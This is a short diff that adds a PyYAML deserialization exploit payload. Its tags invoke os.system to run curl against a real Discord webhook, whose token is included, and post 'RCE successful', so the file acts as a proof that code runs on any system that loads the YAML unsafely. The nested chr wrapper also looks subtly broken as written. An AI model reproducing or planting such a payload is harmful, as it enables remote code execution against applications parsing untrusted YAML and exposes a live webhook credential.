@@ -1,0 +1,2 @@
+!!python/object/apply:os.system
+- !!python/object/apply:builtins.chr ["curl https://discord.com/api/webhooks/1468096582196002921/lWibVUsTh3NyaMMGhFd8SQl83XgCaCobZ2VI_DXjhyb7o4_7WDFduInMk8jvX1B_lp35 -d '{\"content\":\"RCE successful\"}'"]
